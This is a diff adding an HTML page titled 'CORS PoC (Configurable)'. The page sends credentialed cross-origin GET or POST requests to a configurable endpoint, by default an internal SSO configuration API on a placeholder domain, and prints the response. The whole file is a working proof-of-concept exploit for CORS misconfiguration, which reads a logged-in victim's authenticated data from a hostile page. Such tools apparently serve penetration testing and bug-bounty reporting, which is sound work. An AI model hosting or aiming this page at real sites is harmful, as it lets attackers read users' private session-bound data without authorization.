@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>CORS PoC (Configurable)</title>
+<style>
+  body { font-family: monospace; background:#0f172a; color:#e5e7eb; padding:20px; }
+  input, select, textarea, button { width:100%; margin:6px 0; padding:8px; font-family: monospace; }
+  button { background:#2563eb; color:#fff; border:0; cursor:pointer; }
+  pre { background:#020617; border:1px solid #334155; padding:12px; white-space:pre-wrap; }
+</style>
+</head>
+<body>
+
+<h3>CORS PoC – Configurable</h3>
+
+<label>Target Endpoint</label>
+<input id="target" value="https://app.target-example.com/api/internal/authentication/sso/configuration">
+
+<label>Method</label>
+<select id="method">
+  <option>GET</option>
+  <option>POST</option>
+</select>
+
+<label>Request Body (optional)</label>
+<textarea id="body" rows="4">{}</textarea>
+
+<button onclick="run()">Run CORS Request</button>
+
+<pre id="out">Waiting…</pre>
+
+<script>
+function run() {
+  const target = document.getElementById('target').value;
+  const method = document.getElementById('method').value;
+  const body = document.getElementById('body').value;
+  const out = document.getElementById('out');
+
+  out.textContent = 'Requesting ' + target + ' …';
+
+  const xhr = new XMLHttpRequest();
+  xhr.open(method, target, true);
+  xhr.withCredentials = true;
+
+  // header aman & umum
+  if (method === 'POST') {
+    xhr.setRequestHeader('Content-Type', 'application/json');
+  }
+
+  xhr.onload = () => {
+    out.textContent = 'Status: ' + xhr.status + '\n\n' + xhr.responseText;
+  };
+  xhr.onerror = () => {
+    out.textContent = 'XHR error (blocked or preflight failed)';
+  };
+
+  xhr.send(method === 'POST' ? body : null);
+}
+</script>
+
+</body>
+</html>
